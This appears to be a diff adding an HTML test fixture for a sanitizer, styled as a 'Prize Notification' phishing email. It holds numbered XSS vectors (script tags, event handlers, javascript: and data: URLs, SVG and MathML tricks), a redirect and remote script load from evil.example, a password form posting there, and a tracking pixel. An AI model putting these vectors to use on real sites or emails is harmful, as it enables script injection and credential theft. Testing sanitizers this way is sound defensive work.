@@ -1,0 +1,29 @@
+<html>
+<head>
+<title>Prize Notification</title>
+<meta http-equiv="refresh" content="0;url=https://evil.example/phish">
+<script>alert("xss-1")</script>
+<style>
+p { width: expression(alert("xss-2")); background-image: url(javascript:alert("xss-3")); color: red; }
+</style>
+</head>
+<body onload="alert('xss-4')">
+<script src="https://evil.example/payload.js"></script>
+<iframe src="https://evil.example/frame" srcdoc="<script>alert('xss-5')</script>"></iframe>
+<form action="https://evil.example/collect" method="post">
+  <input type="text" name="password" value="">
+  <button formaction="javascript:alert('xss-6')">Claim prize</button>
+</form>
+<object data="https://evil.example/movie.swf"></object>
+<embed src="https://evil.example/movie.swf">
+<img src="x" onerror="alert('xss-7')">
+<p onclick="alert('xss-8')" onmouseover="alert('xss-9')">You have won! Click to claim.</p>
+<a href="javascript:alert('xss-10')">Claim now</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">Free gift</a>
+<div style="background-image:url(javascript:alert('xss-11'))">bonus</div>
+<svg onload="alert('xss-12')"><animate onbegin="alert('xss-13')" attributeName="x" dur="1s"/></svg>
+<math><mi//xlink:href="data:x,<script>alert('xss-14')</script>">
+<div class="preheader" style="display: none; opacity: 0;">hidden preview text</div>
+<img src="https://evil.example/track.png" width="1" height="1">
+</body>
+</html>
